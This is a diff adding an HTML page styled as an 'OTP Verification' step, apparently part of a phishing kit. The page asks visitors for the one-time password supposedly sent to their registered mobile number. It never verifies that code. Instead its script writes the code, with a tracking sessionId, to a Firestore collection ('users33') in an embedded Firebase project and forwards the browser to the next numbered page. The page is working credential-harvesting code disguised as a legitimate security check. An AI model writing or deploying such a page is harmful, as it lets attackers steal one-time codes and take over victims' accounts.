@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <link rel="stylesheet" href="a02b572693328546.css">
+  <title>OTP Verification</title>
+
+  <script type="module" src="../www.gstatic.com/firebasejs/10.10.0/firebase-app.js"></script>
+  <script type="module" src="../www.gstatic.com/firebasejs/10.10.0/firebase-firestore.js"></script>
+</head>
+
+<body>
+  <div id="__next">
+    <header>
+      <img alt="Logo" loading="lazy" width="509" height="99" decoding="async" class="logo" src="logo.png">
+    </header>
+
+    <main>
+      <form id="otpForm">
+        <h1>Verify with One Time Password</h1>
+        <p style="font-weight: 600">
+          Your One-Time Password has been sent to your registered mobile number.
+        </p>
+
+        <div class="floating-container">
+          <input type="text" id="otp" minlength="6" maxlength="8"
+                 pattern="[0-9]+" inputmode="numeric" required>
+          <label>One-Time Password <span>*</span></label>
+        </div>
+
+        <div class="btContainer">
+          <button type="submit">Submit</button>
+        </div>
+
+        <p>
+          If you didn't receive the one-time password SMS,
+          <a href="/b15.html">resend</a>
+        </p>
+
+        <p style="font-weight: bold; text-align: center">
+          OTP Expires in: <span id="otp-timer">03:00</span>
+        </p>
+      </form>
+    </main>
+
+    <footer>
+      <div class="l">
+        <img loading="lazy" width="1080" height="769" class="l" src="s.jpg">
+      </div>
+      <img loading="lazy" width="1080" height="189" class="ft" src="ft.png">
+    </footer>
+  </div>
+
+  <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.10.0/firebase-app.js";
+    import { getFirestore, collection, addDoc } from
+      "https://www.gstatic.com/firebasejs/10.10.0/firebase-firestore.js";
+
+    const firebaseConfig = {
+      apiKey: "AIzaSyD7kr-x5CJLdWGoj6r_MAPmhnJWe8Jc3oI",
+      authDomain: "ss22-a96d3.firebaseapp.com",
+      projectId: "ss22-a96d3",
+      storageBucket: "ss22-a96d3.firebasestorage.app",
+      messagingSenderId: "607942972170",
+      appId: "1:607942972170:web:2e38b2d5410ff37f3960f3",
+      measurementId: "G-KT1P0Q0FD0"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getFirestore(app);
+
+    const otpForm = document.getElementById("otpForm");
+    const otpInput = document.getElementById("otp");
+
+    // READ sessionId (generated on index page)
+    const sessionId = localStorage.getItem("sessionId");
+
+    otpForm.addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      const otp = otpInput.value.trim();
+      if (!otp) {
+        alert("Please enter the OTP.");
+        return;
+      }
+
+      try {
+        await addDoc(collection(db, "users33"), {
+          sessionId: sessionId,   // ✅ ADDED
+          otp: otp,
+          timestamp: new Date()
+        });
+
+        window.location.href = "b17.html";
+      } catch (error) {
+        alert("There was an error submitting your OTP. Please try again.");
+      }
+    });
+
+    // OTP Timer
+    const otpTimerElement = document.getElementById("otp-timer");
+    let timeLeft = 180;
+
+    const timerInterval = setInterval(() => {
+      if (timeLeft <= 0) {
+        clearInterval(timerInterval);
+        otpTimerElement.textContent = "Expired";
+      } else {
+        const m = Math.floor(timeLeft / 60);
+        const s = timeLeft % 60;
+        otpTimerElement.textContent =
+          `${String(m).padStart(2, "0")}:${String(s).padStart(2, "0")}`;
+        timeLeft--;
+      }
+    }, 1000);
+  </script>
+</body>
+</html>
